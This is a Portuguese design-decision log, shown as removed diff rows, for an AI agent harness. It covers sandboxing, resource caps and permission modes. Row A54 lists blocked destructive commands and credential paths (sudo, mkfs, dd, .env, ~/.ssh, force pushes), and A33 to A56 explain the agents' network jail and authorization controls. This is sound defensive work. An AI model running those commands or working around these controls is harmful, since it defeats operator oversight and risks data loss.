-| A19 | Q48 (proposta da sessão par): "o ai-jail não limita memória; `rlimits.rs` só NPROC/NOFILE/CORE/FSIZE, `RLIMIT_AS` de propósito fora" (lido no fonte da v2.6.4) | **Confirmado para a 1.21 instalada aqui**, medido e não só lido: `--rlimits` vem ligado (`src/operations/jail.ts:262`) e dentro do jail `ulimit -a` dá `-u 4096`, `-n 65536`, `-c 0`, com `-v`, `-m`, `-d` e `-t` ilimitados. O processo do jail fica no cgroup de quem o chama, então um scope em volta do hx cobre o jail. O `Budget` do hx só limita tokens, USD, tempo e contagens (`src/kernel/budget.ts:14-27`); nada em `src/operations/` limitava RAM/CPU | `ai-jail --dry-run -v` e `ai-jail -- bash -c 'ulimit -a; cat /proc/self/cgroup'` em 2026-10-04 |
-| A20 | Q48: tetos do scope `MemoryMax + MemoryHigh + CPUQuota + TasksMax`, e `OOMScoreAdjust` inválido em scope | **Divergente em três pontos medidos; o resto confirmado.** (a) `systemd-run --user --scope -p MemoryMax -p MemoryHigh -p CPUQuota -p TasksMax` funciona (systemd 261; `memory.max`, `memory.high`, `cpu.max`, `pids.max` aplicados) e `OOMScoreAdjust` é recusado (`Unknown assignment`): o hx grava `oom_score_adj = 500` no próprio processo, herdado pelos filhos. (b) **Só `MemoryMax` não limita nada aqui:** com 32 GB de swap, um processo de 200 MB num teto de 64 MB "sobreviveu via swap"; daí `MemorySwapMax=0` (o protótipo do `hx-vm-wizard.sh` tem a mesma lacuna). (c) **`MemoryHigh` sai:** sem swap, a memória anônima acima dele não é recuperável e o processo fica estrangulado até o timeout (saída 124 em 30 s) em vez de morrer no OOM (137 sem `MemoryHigh`). (d) **`OOMPolicy=continue`:** o padrão `stop` derruba o scope inteiro, hx incluído (SIGTERM, 143), no 1º OOM de um filho, e o run não chegaria a gravar `halted_resources`. Os quatro tetos efetivos são `MemoryMax`, `MemorySwapMax=0`, `CPUQuota`, `TasksMax` | `scopeArgv` em `src/kernel/resources.ts:255`; `test/kernel/resources.test.ts` "Q48.3", "Q48.4" |
-| A21 | Q48: "processos de ferramenta e o processo do hx rodam sob `systemd-run --user --scope`" | **Feito de outro jeito:** em vez de envolver cada comando (teto multiplicado por comando e por worker em paralelo; heap do hx fora) ou reexecutar o hx dentro do `systemd-run` (argv frágil no executável compilado, `/$bunfs/`), o hx **move o próprio processo** para um scope `hx-run-*.scope` com `busctl --user call … StartTransientUnit` e `PIDs=[pid]`. Ferramentas, ai-jail, portões e `bun test` são filhos e somam no mesmo teto do run. Como o hx continua vivo depois do OOM de um filho, ele lê `memory.events` (`oom_kill`) do próprio cgroup. Scope sem controlador delegado (a unidade é criada, mas `memory.max` não existe) conta como sem teto | `enterScope`, `missingControllers` em `src/kernel/resources.ts:323-379` |
-| A22 | Q48: "`flock` em `$XDG_RUNTIME_DIR/hx-run.lock`" | **Trava por arquivo exclusivo (`wx`) com pid e token, não `flock`:** o Bun não expõe `flock` sem FFI (T1). O que o `flock` daria (liberar quando o dono morre) vem da conferência do pid: dono morto (OOM, SIGKILL) conta como trava velha e é tomada. Filhos do run herdam `HX_RUN_TOKEN` e não disputam a trava nem criam scope: herdam o do pai (um `bun run check` dentro do run, um `hx check` no portão) | `acquireRunLock`, `govern` em `src/kernel/resources.ts:185,481` |
-| A23 | Q48 E: "portões e `bun test` sob o mesmo teto; considerar `--smol`; limitar o paralelismo dos portões" | **Teto: sim, por construção (A21). Paralelismo: já é 1:** `runGates` roda os portões em sequência (`src/validation/gates.ts:111`). **`--smol` não entra:** troca memória por GC mais frequente, sem medição neste repo; o comando do portão é config do projeto. Ficam **fora da trava e do scope** `hx mcp` (servidor longo; travar bloquearia todo run com o Claude Code aberto) e a TUI interativa: risco residual | leitura de `src/validation/gates.ts`, `src/cli.ts` |
-| A24 | Q48 A: "load acima de `max_load` recusa o run", com padrão derivado das CPUs | **Load desligado por padrão (`max_load = 0`), opt-in.** O 1º CI da branch reprovou no macOS: o runner tinha load de 1 min 19,65 em 5 CPUs, e o padrão 2 × CPUs (10) recusou `hx check`/`hx run` em testes que nada têm a ver com recurso. O load mede fila de execução (no macOS conta de outro jeito), não memória; a CPU do próprio run já tem teto no `CPUQuota`. A admissão por memória fica ligada (10% da RAM) e não se aplica sem `/proc/meminfo` | CI `37255508476` (macos-latest); `defaultResources` em `src/kernel/resources.ts` |
-| A25 | Q49 (pedido): "emitir o fim de sessão onde a run conclui (hoje `wikiCloseout`)" | **Feito no `run_end`, não no `wikiCloseout`.** O `session-end` já saía no `run_end`/`agentic_run_end` desde `43ac01d` (`src/memory/client.ts:218`), para todo desfecho; o `wikiCloseout` (`src/workflows/implement.ts:102,112,154`) só roda nos caminhos aprovados e é no-op sem wiki, então emitir lá duplicaria o evento (fere Q49.1) e pularia runs sem wiki e o modo agêntico. **Lacuna real achada:** o envio era fire-and-forget e o `hx run`/`hx resume` saem com `process.exit` logo depois, cortando o `session-end`; agora a CLI espera o fechamento com teto de 15 s (`flushMemory`, `src/cli.ts:59`) | leitura de código; `test/memory/hook-contract.test.ts` "Q49.1" |
-| A26 | Q49: evidência da sessão de origem (85% bruto, 91% de pre/post-tool-use, 34 handoffs abertos e 31 expirados, maior projeto = raiz do workspace) | **Conferido pela API, sem ler o banco** (2026-10-05, ai-memory 2.4.0 em `127.0.0.1:49374`). Confirmado: o `session-end` cria "summary page + open handoff" (`journalctl --user -u ai-memory`, página `sessions/<uuid>.md`), e a linha de `memory_handoff_list` traz `from_session_id` e `state`; `memory_forget_sweep` em `dry_run` dá `observations_prunable: 0` (coerente com `observation_retention_days = 0`). No projeto `hx`: 16 handoffs abertos, todos de `claude-code`, nenhum do `hx`; 13.979 observações em 55 sessões. **Não re-medido:** os percentuais e os totais do banco inteiro (exigiriam ler o SQLite). **Divergente para o hx:** o hx nunca abre sessão na raiz do workspace — o projeto é `[memory].project` ou o nome da raiz do `config.toml`; a mistura medida vem dos hooks do Claude Code, fora do hx | `curl` em `/healthz`, `tools/list`, `memory_handoff_list`, `memory_status`, `memory_forget_sweep {dry_run}` |
-| A27 | Q49.2: aceitar ou cancelar o handoff da sessão concluída | **Aceitar** (`memory_handoff_accept` com `handoff_id`): muda o estado para `accepted`. O `cancel` do servidor marca `expired`, e o operador definiu fechar como aceitar, não descartar. Só `completed*` (inclui `completed_unreviewed`, que conclui a run) fecha; `halted_*` **e `failed_*`** deixam o handoff aberto (trabalho pendente). O handoff é achado por `from_session_id = sessionUuid(runId)`, com até 5 tentativas a cada 300 ms (o servidor processa o `session-end` em fila); nunca se aceita o de outra sessão | `acceptOwnHandoff` em `src/memory/exporter.ts:255`; `test/memory/closeout.test.ts` "Q49.2" |
-| A28 | Requisito do operador (2026-10-05) × ADR-0022: "nenhum caminho apaga histórico sem meu consentimento" | **O requisito vence onde conflita.** O hx não implementa poda, expiração nem compactação automáticas: o fechamento só muda estado (aceite) e escreve (registro); o único caminho que apaga é `hx memory prune`, que mostra antes e exige `--yes` (Q49.9). **Resolvido pela emenda do ADR-0022 (2026-10-05, `dfe20e9`):** o ADR passou a dizer que nenhum histórico é apagado sem o consentimento do operador (nem instalação, nem timer, nem servidor), que fechar handoff é mudar estado e que o timer diário só faz backup, relatório (`forget-sweep --dry-run`) e `compact` (que não apaga linhas). A garantia de "nada apaga sozinho" também depende do config do servidor do ai-memory, que roda um *forget sweep* agendado sem flag para desligar: `observation_retention_days = 0`, `cold_threshold = 0.0` e `hard_delete_after_days = 36500` o neutralizam (ADR-0022). Resto a emendar no ADR: a frase da linha 34 ("O bruto é apagado quando a tarefa termina") ainda contradiz a emenda | requisito do operador; `test/memory/closeout.test.ts` "Q49.9"; `test/cli/memory.test.ts` "Q49.9" |
-| A29 | Q49.8: registro pequeno da sessão × M2 (texto livre da tarefa não vai ao ai-memory, `src/memory/exporter.ts:9`) | **Dois lugares.** (a) Linha local em `<runsDir>/memory-sessions.jsonl` (`runId`, sessão, projeto, título = 1ª linha da tarefa redigida em 80 caracteres, desfecho, início/fim, custo, arquivos tocados por `write_file`/`edit_file`, `report.json`, handoff aceito), gravada mesmo com o ai-memory fora (nunca rastro zero) e listada por `hx memory sessions`. (b) Página fixada `hx-sessions/<runId>.md` no ai-memory com os mesmos campos **sem o título** (M2); fixada e `semantic`, o decaimento não a remove. Arquivos tocados por worker/`claude -p` não entram (só as ferramentas do loop do hx): risco residual | `close`/`sessionPage` em `src/memory/exporter.ts:213,347`; `test/memory/closeout.test.ts` "Q49.8" |
-| A30 | Q49.3: perfil `lean` e padrão | **`[memory].profile = "lean"`** tira `tool_call` da exportação e força `capture_tool_io = false`; **o padrão continua `default`** (compatível: quem já liga a memória não perde o `post-tool-use`, que no servidor guarda só o nome da ferramenta). Valor desconhecido é recusado no `loadConfig`. O registro da sessão continua vendo `tool_call` (só não o exporta) | `src/memory/exporter.ts:139`; src/config.ts:365; `test/memory/closeout.test.ts` "Q49.3" |
-| A31 | Q49.5: `[memory].enabled` sem `[memory].project` — aviso forte ou recusa | **Recusa da memória, não da run.** Sem projeto explícito a run não exporta nem registra as ferramentas `memory_*` (`memoryActive`, src/config.ts:375), emite `memory_skipped {reason: project_implicit}` e o `hx doctor` mostra "DESLIGADA" (texto e `active: false` no JSON). Antes caía em `basename(root)` — num worktree, o nome do worktree (A15) — e gravava no projeto errado; recusar é o menor default seguro e reversível (basta definir o projeto). Nenhuma run é recusada | `src/orchestrator/machine.ts:292,313,402`; `test/orchestrator/e2e-fake-llm.test.ts` e `test/cli.test.ts` "Q49.5" |
-| A32 | Q49.9: como apagar com consentimento | **`hx memory prune` delega ao `memory_forget_sweep` do servidor**, sempre primeiro em `dry_run` (lista o que sairia); só com `--yes` **e** algo a remover chama a varredura real. Sem confirmação interativa (o comando roda igual em TTY e em script). A varredura do servidor tem um passo de TTL que apaga até página fixada com `expires_at`; o hx não grava `expires_at` nas páginas de sessão | `prune` em `src/cli-commands/memory.ts:38`; descrição de `memory_forget_sweep` em `tools/list` |
-| A33 | Q50 (achado medido em 2026-10-05): "o jail do `hx run` não tem rede" (HANDOFF, `<run_context>`) | **Refutada para o modo do orquestrador; válida só para workers.** O `jailArgv` sem capacidades não passava `--no-network` (`main` @ `f1025bd`, `src/operations/jail.ts:392-395`), então valia o `~/.ai-jail` do operador (`network = true`): de dentro do jail, `curl https://proxy.golang.org/` respondeu 200 — e o `run_command` de `main`/`implementer`/`reviewer`/`reader` e os portões rodam nesse modo. O `<run_context>` dizia "not restricted by hx (ai-jail defaults for the operator's machine)". Corrigido: `--no-network` explícito também no modo do orquestrador (`src/operations/jail.ts:396`); loopback continua de pé (medido: servidor local dentro do jail responde), então testes com servidor em `127.0.0.1` seguem verdes | `test/operations/jail.test.ts` "NET.1" (argv e `curl` real) |
-| A34 | Q50 × Q38: a rede da pesquisa é allowlist de domínio (gateway SOCKS da Q38) ou internet aberta? | **Internet aberta, com registro (decisão do operador, 2026-10-05).** A allowlist não serve a pesquisa (o destino não é conhecido antes) e a Q38 só atende clientes SOCKS no shell. A internet entra como **ferramenta** (`web_fetch`/`web_search`) no processo do hx, não como rede do jail: o shell de todo perfil segue sem rede, cada acesso vira `web_access` e a guarda de SSRF fica no código. A Q38 continua como está (allowlist do shell de worker) | `src/tools/web.ts:76`, `:351` |
-| A35 | Q50: onde mora a permissão — perfil de agente × política de worker × campo `network` da Q38 | **Nos dois, com o mesmo vocabulário `none`/`open`.** Perfil: `network:` no frontmatter (`src/subagents/profiles.ts:20`). Worker: `network = "none"`/`"open"` em string; a lista de hosts da Q38 continua aceita no mesmo campo e implica `none` (`src/workers/config.ts:87`) — compatível com toda política existente. Teto no vanilla: só `researcher` chega a `open` (`config.ts:102`); nunca delegável por grant. Toda escolha de ferramentas de um perfil passa por `profileTools` (`profiles.ts:32`), que tira `web_*` de perfil sem `open` mesmo quando ele não lista ferramentas (antes, perfil sem lista recebia o registry inteiro) | `test/subagents/profiles.test.ts`, `test/workers/config.test.ts` "NET.2/NET.3" |
-| A36 | Q50: busca sem chave — DuckDuckGo HTML × API paga | **DuckDuckGo HTML** (`https://html.duckduckgo.com/html/?q=`), escolha do operador: sem chave nem custo; o parser lê `result__a`/`result__snippet` e descarta anúncios (`y.js`). Risco aceito: o motor pode limitar ou mudar o HTML; o `web_search` então devolve `ERROR: … no results` em vez de inventar | `src/tools/web.ts:304`; sonda real de 2026-10-05 (10 resultados para "bun runtime") |
-| A37 | Q51: classe de falha de `halted_idle` — `env` ou `agent` | **`env`.** Toda decisão do agente emite evento (`llm_call`, `tool_call`, `delegate`…); uma hora sem nenhum evento quer dizer que nada no run se moveu: comando, `claude -p`, worker ou provedor travado além do próprio timeout. Não é escolha do modelo (`agent`) nem estouro de gasto (`budget`, que fica com `time_limit`). Coerente com `halted_resources` (Q48): causa do ambiente, retomável | `failureClassOf` em `src/workflows/types.ts`; `finishAgentic` em `src/orchestrator/machine.ts`; `test/orchestrator/idle.test.ts` "IDLE.2" |
-| A38 | Q51 × Q20.3: com `max_wall_seconds` ligado por padrão, o filho de `delegate`/`spawn_team` herdava **30%** do tempo de parede (`childBudget`) — 54 min de 3 h | **O tempo de parede não é mais fatiado:** o filho recebe o teto do run e o prazo restante do pai (Q20.3 segue valendo). Com a fatia, um filho que trabalha seria parado aos 54 min, contra a regra do operador ("se está trabalhando, continua"); o filho parado é coberto pelo watchdog ocioso, que é do run e vê os eventos do filho. Custo, tokens e chamadas continuam fatiados | `childBudget`/`childBudgetFrom` em `src/kernel/budget.ts`; `test/kernel/budget.test.ts` "IDLE (A38)" |
-| A39 | Q51: onde moram os padrões 3 h / 1 h | **No loader (`DEFAULT_TIME_LIMITS` em `src/config/index.ts`), para `[budget]` e `[budget_agentic]`;** o `defaultBudget()` do núcleo continua com tudo desligado (0), para quem monta um `Budget` à mão (testes, `hx mcp` por injeção) não herdar um relógio. O watchdog é do **run** (`run`/`resume`/`runWorkflow`/`runAgentic`), não do agente; fica **fora** da sessão interativa (`openSession`, a espera pelo operador é ociosa por natureza) e do caminho legado (`runLegacy`) | `src/config/index.ts`; `armIdle` em `src/orchestrator/machine.ts` |
-| A40 | Q52: de onde sai o orçamento dos filhos no `--agentic` e qual é a fatia justa | **De `[budget_agentic]`, com a regra de fatia de sempre.** Antes só o gerente usava `[budget_agentic]`; `delegate`/`spawn_team` tiravam a fatia do `[budget]` normal (`max_llm_calls = 80` no observatório: filhos parados em "gasto=70 teto=70" e "gasto=80 teto=80", run `20261005T170638-8b305b`). Agora o `runAgentic` troca o `Orchestrator.budget` por `[budget_agentic]` e refaz o registry: gerente, filhos e `<run_context>` deles leem o mesmo teto. A fatia continua a de `childBudgetFrom`: 30% do teto (`delegate`) ou 30%/n (`spawn_team`, com n = atribuições da chamada; até 2026-10-08 o código dividia pelo número de perfis delegáveis, o que com 16 perfis dava ~2% a cada trabalhador; `test/tools/team.test.ts` "BUDGET") somados ao gasto do run e limitados ao teto — "o que resta" entra como limite, não como base; teto 0 segue ilimitado no filho. **Descartado:** 30% do que resta (encolhe em progressão geométrica e mata a re-delegação, que o run real fez 4 vezes). A sessão interativa (`openSession`) não muda: risco residual | `runAgentic` em `src/orchestrator/machine.ts`; `test/orchestrator/agentic-honesto.test.ts` "AG.1" |
-| A41 | Q52: identidade do git no `commit` dentro do jail | **Resolvida no host e passada no ambiente do comando.** No modo do orquestrador o ai-jail não herda o ambiente (`--inherit-env` vem desligado) nem vê o `~/.gitconfig`; medido: `git commit` no jail sai com "unable to auto-detect email address (got '…@ai-sandbox.(none)')". Ordem: `git -C <raiz> config user.name/user.email` no host (local + global) → `[git] user_name/user_email` do config → `hx <hx@localhost>`. Vai como prefixo `GIT_AUTHOR_*`/`GIT_COMMITTER_*` do `git commit` (não como `--env` do ai-jail): vale igual em jail, local, ssh e container. O `commit` é a única escrita de git do harness no jail (o diff do revisor usa índice temporário com `git add -N`, sem commit; o snapshot roda no host) | `resolveGitIdentity`/`gitIdentityEnv` em `src/tools/agentic.ts`; `test/tools/agentic.test.ts` e `test/operations/jail-git.test.ts` "AG.2" |
-| A42 | Q52: desfecho do `--agentic` quando o commit falhou ou o trabalho delegado falhou | **`halted_commit_failed` e `halted_delegation_failed`, nunca `completed`.** Decide a **última** tentativa de `commit`: falha do git (`commit_failed`) → classe `env`; recusa dos portões (`commit_attempt passed=false`) → `agent`; um commit posterior bem-sucedido limpa. Uma delegação com `ok=false` (`delegate_done`/`child_done`) fica pendente até uma delegação posterior **ao mesmo agente** dar certo; o commit não a cobre (no run real o gerente commitou só a lógica pura depois de duas falhas). Classe `budget` se alguma pendente parou por `budget_exceeded`/`time_limit`, senão `agent`. O que faltou vai em `incomplete` no `report.json` e no `agentic_run_end`; o resultado das ferramentas avisa o gerente, e o perfil `manager` abre a mensagem final com o fato. **Descartado `completed_partial`:** o prefixo `completed` fecha o handoff do ai-memory (A27) e a TUI o pinta de verde. Run sem nenhuma tentativa de commit segue com o desfecho do gerente (risco residual) | `AgenticLedger` em `src/orchestrator/agentic-outcome.ts`; `test/orchestrator/agentic-honesto.test.ts` "AG.3" |
-| A43 | Q52 × Q08: `failureClass` do `--agentic` | **Sempre que `outcome ≠ completed`.** O `finishAgentic` só preenchia a classe em `halted_resources`/`halted_idle`; agora usa `failureClassOf` como as outras saídas (classe explícita do A42 quando há) | `finishAgentic` em `src/orchestrator/machine.ts` |
-| A44 | Q53: como o filtro do `run_command` trata a barra invertida | **Como o bash.** Fora de aspas a barra torna literal o próximo caractere (inclusive `\|`, `;`, `>`, `&` e espaço); entre aspas duplas só `\"`, `\\`, `\$` e `` \` `` escapam e a barra some — antes de qualquer outro caractere ela fica; entre aspas simples nada escapa. Barra no fim do comando (continuação de linha) é recusada. Critério: **o filtro vê o mesmo argv que o bash executa** (o teste compara com o `bash` real). Antes, `\"` fechava as aspas e o `\|` de uma regex virava pipe: 8 `grep` de leitura recusados no run `20261005T201818-f5c59e` | `parseCommand` em `src/tools/shell.ts`; `test/tools/shell-quotes.test.ts` |
-| A45 | Q54: semântica dos campos novos do `llm_call` | **`model` segue sendo o servido; `requestedModel` sempre presente; `durationMs` é o tempo de parede de `complete()`.** Ou seja: do envio da 1ª tentativa ao fim do corpo, incluindo retries, fallback e o streaming inteiro, que é o que o agente esperou. A latência só do modelo servido fica para quando houver uso (o `model_fallback` já marca a troca). `cachedTokens`/`cacheCreationTokens` só aparecem quando > 0 (provedor que não reporta ≠ zero). No Langfuse os campos novos vão no `metadata`, não no `usageDetails`: o `inTokens` do hx já inclui o cache (convenção OpenAI) e a soma do Langfuse contaria duas vezes. O sink `onEvent` do cliente não estava ligado em produção, então `llm_retry`/`cost_unknown` nunca chegaram a um `events.jsonl`; agora estão ligados | `complete` em `src/kernel/llm.ts`; `llm_call` em `src/kernel/loop.ts`; `payloadMeta` em `src/observability/langfuse.ts` |
-| A46 | Q54: o 400 `model_not_found` repetido antes de cada 200 e os trios de 401 | **É o hx (e a falha de refresh do proxy): memória de 15 min por cliente.** Com o modelo fora do catálogo, cada `complete()` pedia o modelo primário, levava o 400 e caía no fallback; agora o modelo indisponível fica fora da cadeia por 15 min (o proxy recarrega o catálogo a cada 3 h e num restart; 15 min não prende o run num fallback depois que o modelo volta). O salto não gera evento: o `llm_call` mostra `requestedModel ≠ model`. 429 não é memorizado (cooldown é por credencial e curto). **Descartado:** tirar o modelo da cadeia até o fim do run (um run de 3 h não veria o modelo voltar). **Os 401 são a suíte de testes; nenhum caminho de produção manda requisição sem chave.** `test/cli.test.ts` passou a usar um proxy falso (`Bun.serve`) que responde 401 e conta os hits, e o `projeto()` grava o `base_url` dele. Os testes que querem "proxy fora" seguem em `127.0.0.1:9`. **Descartado:** bloquear o proxy real no preload, porque o preload não alcança os `hx` subprocessos | `#skipUnavailable` em `src/kernel/llm.ts`; `test/cli.test.ts` |
-| A47 | Q54: alias de ferramenta do CLIProxy (OAuth do Claude) | **O 500 `restore Claude OAuth tool name` repete como 502/503/504, e o nome vazado recebe uma dica, sem mapeamento.** É falha do proxy, não do pedido, e outra amostra do modelo costuma passar; esgotadas as tentativas, vai para a cadeia. Quando o alias vaza (`meadow_read_file`, `mcp__economy_require`), o `ERROR: unknown tool` diz o nome real (`read_file`, se o nome termina em `_<ferramenta>`) e o modelo chama de novo. **Descartado:** executar pelo alias (seria adivinhar uma ferramenta, inclusive mutante, a partir de um nome inventado pelo proxy). O proxy não é alterado. **2026-10-12: alias com candidato único é executado (decisão do operador).** Nos 26 runs do finance-plan, 14 chamadas recusadas assim custaram uma iteração cada, todas com um só candidato. Candidato = ferramenta registrada `t` com o nome igual a `<palavra>_t`, palavra em `^[a-z]+$`; o loop resolve o alias antes da repetição, do `complete_task`, dos hooks e da permissão (que veem o nome real), emite `tool_alias_resolved {agent, alias, tool}`, o `tool_call` registra o nome real e o resultado leva a linha ``(called as `<alias>`; ran `<tool>`)``. Sem candidato único, segue a recusa com a dica | `proxyAliasFailure` em `src/kernel/llm.ts`; `resolveAlias`/`aliasCandidates`/`#aliasHint` em `src/tools/registry.ts`; `runToolCalls` em `src/kernel/loop.ts` |
-| A48 | Q54 × A42: delegação cujo filho lança | **Conta como delegação que falhou.** `delegate` emite `delegate_done ok=false` com `reason` `llm_error` (LLMError) ou `exception` e relança: a ferramenta continua respondendo `ERROR: running 'delegate' failed` ao gerente. Em `spawn_team`, o filho que lança vira resultado `ok=false` com `ERROR: …` e `child_done`, e os irmãos seguem. Antes, o `Promise.all` rejeitava sem `child_done` e o trabalho dos irmãos se perdia. O `AgenticLedger` não muda: lê os mesmos eventos | `thrownReason` em `src/tools/subagent.ts`; `runOne` em `src/tools/team.ts` |
-| A49 | Q54: modelo de perfil vanilla sem cadeia num projeto com `[fallback_models]` próprio | **Cadeias padrão no código, sob as do usuário e do projeto, e aviso no `hx doctor`.** O perfil vanilla (`reviewer` = `gpt-5.6-terra`, `manager` = `claude-opus-5-5`, `reader`/`researcher` = `gpt-oss-120b-medium`) chega a todo projeto pelo piso do ADR-0018, mas a cadeia dele só existia no `config.toml` do repo do hx. O 429 de cota (`usage_limit_reached`) já era fallbackable desde o Q07 (testado com a config real): faltava a cadeia, não a regra. As do projeto vencem modelo a modelo, e `modelo = []` desliga uma cadeia padrão. O doctor lista modelo de papel/perfil sem nenhuma alternativa. **Risco:** a tabela padrão envelhece com os perfis; ela fica ao lado dos perfis vanilla quando um deles trocar de modelo | `DEFAULT_FALLBACK_MODELS`/`modelsWithoutFallback` em `src/config/index.ts`; `hx doctor` em `src/cli.ts` |
-| A50 | Q55 × §2 (não objetivo "classificador LLM como única barreira de aprovação"): quem decide no modo `auto` | **Substitui o não objetivo para o `auto`, por decisão do operador (2026-10-05: "os agentes mais inteligentes deveriam ter a liberdade de rodar os comandos necessários ou autorizar os comandos necessários").** A barreira é o ai-jail (sem rede, escrita confinada) **mais um piso determinístico** que ninguém autoriza; dentro deles, o agente decide. Não há classificador LLM: piso e classes são código. **Descartado:** o primeiro desenho desta trilha (pausar e esperar `hx approve` do operador por arquivo, com timeout) — o operador não quer aprovar nada | [ADR-0024](../adr/ADR-0024-modo-de-permissao-auto-agentes-decidem-dentro-do-jail-e-de-um-piso-deterministico.md); `src/permissions/policy.ts` |
-| A51 | Q55: `auto` fora do jail | **Funciona, com aviso.** Em `local`/`ssh`/`container` a barreira é só o piso: o report grava `auto_without_jail` e o `hx doctor` avisa. **Descartado:** exigir jail (o operador roda em VM e por ssh) | `Orchestrator` em `src/orchestrator/machine.ts`; `test/orchestrator/permissions-auto.test.ts` "Q55.3" |
-| A52 | Q55: como o filho obtém permissão para o destrutivo no `--agentic` | **Ferramenta `authorize(agent, pattern, reason)` do gerente**, determinística e auditável: o filho recebe `BLOCKED: needs authorization from the manager: <motivo>` e relata; o gerente autoriza e delega de novo; a autorização vale até o fim do run para aquele perfil (ou `*`). `pattern` = tokens exatos de cada parte destrutiva (`*` final libera o resto) ou `path:<glob>` para caminho protegido; padrão que cai no piso é recusado. **Descartado:** chamada síncrona ao modelo do gerente para julgar (não determinística, cara, injetável pelo pedido); prefixo de tokens como a allowlist (`rm -rf build` cobriria `rm -rf build src`) | `AutoPolicy.authorize`/`authorizeTool` em `src/permissions/auto.ts`; `test/permissions/policy.test.ts`; `test/orchestrator/permissions-auto.test.ts` "Q55.5" |
-| A53 | Q55: quem tem autoridade | **Campo `authority: true` no frontmatter do perfil; hoje só o `manager`.** Roda o destrutivo direto e, só no `auto`, recebe `authorize` injetada pelo orquestrador (`toolsOf`), fora do `tools:` porque só existe nesse modo. O piso vale também para ele | `AgentProfile.authority` em `src/subagents/profiles.ts`; `.ai/agents/manager.md` |
-| A54 | Q55: o piso e as classes | **Piso:** escrita/remoção fora da raiz (comando não só-leitura com caminho de fora; `write_file`/`edit_file` fora), `.env*`/`*credentials*`/`~/.ssh`/config do CLIProxy (leitura ou escrita, qualquer ferramenta), `sudo`/`doas`/`su`/`runuser`/`pkexec`, disco/sistema (`mkfs*`, `dd of=`, `fdisk`, `parted`, `wipefs`, `shutdown`, `reboot`, `poweroff`, `halt`, `systemctl reboot\|poweroff\|halt`), `git push --force`/`-f`/`+refspec` ou para `main`/`master`; através de wrappers e `bash -c`; comando ilegível varrido pedaço a pedaço. **Destrutivo:** Q32 + `git push`, `git reset --hard`, `git clean` (exceto `-n`), `git checkout`/`restore` em massa (`.`, `:/`, diretório, glob ou mais de 3 caminhos; `checkout -f`), `chmod/chown/chgrp -R`, escrita protegida, comando ilegível e `ask` de hook. O hook do strict não ganha as famílias novas (o strict não muda) | `floorReason`/`classifyCall` em `src/permissions/policy.ts`; `test/permissions/policy.test.ts` |
-| A55 | Q55: sem gerente — workflow e workers | **O destrutivo de agente sem autoridade fica BLOCKED** com a explicação (não há quem autorize); o benigno roda. Workers (ADR-0016) usam a mesma política sem gerente, com a capacidade de caminhos do jail deles intacta; a marca `permitted` no `ToolContext` (só o loop põe) é o que dispensa a allowlist no `run_command` | `runnerFor(…, { worker: true })` e `AutoPolicy.withAllowlist`; `test/orchestrator/permissions-auto.test.ts` "Q55.3/Q55.5" |
-| A56 | Q55: auditoria e texto para o modelo | **Eventos `auto_command` (todo comando fora da allowlist que roda, com `classification` e `authorizedBy` = `auto`/`authority`/`manager:g<n>`), `auto_blocked` (toda recusa, com `floor`) e `authorization_granted`; autorizações também em `.ai/runs/<runId>/authorizations.jsonl` e em `hx authorizations [--run] [--json]` (só leitura).** No `<run_context>`, só no `auto`, a linha `permissions: auto — …` por papel (autoridade, filho com gerente, sem gerente); no `strict`, o BLOCKED da allowlist diz como o operador libera em vez de "Ask the human to authorize it." Portão de hook segue síncrono (nada espera humano); `checkToolCall` ganha `collectAsk` para que um `ask` não esconda uma negação dura posterior. Q51 intocado | `src/permissions/auto.ts`, `src/cli-commands/authorizations.ts`, `src/prompts/run-context.ts`, `STRICT_HINT` em `src/tools/shell.ts`, `src/hooks/registry.ts` |
-| A57 | Q56 × SPEC-0011 F37: onde fica o jail do MCP | **Fora do servidor; dentro de cada run.** O servidor só lança e lê runs; quem executa ferramentas é o run, pelo backend do projeto (`jail` por padrão, falha fechado — Q31). Com o servidor no jail, o run destacado herdava um jail sem rede/chave e aninhado ao próprio, o registro do projeto caía (`CONNECTION_CLOSED`) e o `ai-jail` regravava o `.ai-jail` do repo. A F37 fica substituída por esta | `.mcp.json`; `test/cli.test.ts` "Q56.7"; ADR-0025 |
-| A58 | Q56: quem escolhe o runId | **Quem lança.** `hx_start` gera o id (mesmo formato do Orchestrator) e passa `--run-id`; assim devolve o id na hora, sem esperar nem adivinhar pela pasta mais nova (corrida com runs em paralelo). `assertRunId` valida antes de qualquer efeito | `Orchestrator` (`opts.runId`), `src/cli.ts` (`--run-id`); `test/orchestrator/run-id.test.ts`, `test/cli.test.ts` "Q56.1" |
-| A59 | Q56: como o run fica destacado e onde moram pid e log | **`setsid` + `unref`, stdio em arquivo, tudo dentro da pasta do run.** `process.json` (pid, início, modo) e `process.log` ficam em `.ai/runs/<id>/` — nada novo fora da pasta de runs do projeto (que o git dos projetos já ignora). O `hx_start` espera até 3 s pelo primeiro evento; se o processo sai antes (admissão Q48 recusada, config inválida), devolve o motivo com o fim do log e apaga a pasta, sem run fantasma. Interromper confere em `/proc/<pid>/cmdline` que o pid ainda é do run | `src/mcp/control.ts`; `test/mcp/control.test.ts` |
-| A60 | Q56: os `hx__<workflow>` síncronos | **Ficam, com aviso.** A descrição ganha "Synchronous: blocks until the workflow ends. Prefer hx_start for long work." Removê-los quebraria quem já os usa; o caminho novo cobre o mesmo uso sem prender a sessão | `src/mcp/server.ts`; `test/mcp/server.test.ts` |
-| A61 | Q57 × Q01 (D2): IMPLEMENT que para no limite depois de escrever | **Os portões decidem sobre o que existe.** Só `max_iterations` e `exploration_limit` da fase IMPLEMENT, e só quando o diff do working tree (com arquivos novos, sem a pasta de runs do hx) mudou em relação ao de antes da fase: emite `implement_limit_salvaged {reason}` e segue a VALIDATE (verde → REVIEW, vermelho → CORRECT de costume). Sem diff novo ou com o git falhando, `halted_no_progress` como em Q01. `repetition_limit`/`truncated` e o CORRECT ficam fora: loop repetido não é progresso, e o CORRECT já tem o orçamento de correções. O `runLegacy` não muda | `src/workflows/implement.ts` (`SALVAGEABLE`); `test/workflows/runner.test.ts` "Q57.1"; `test/orchestrator/e2e-fake-llm.test.ts` "Q57.1" |
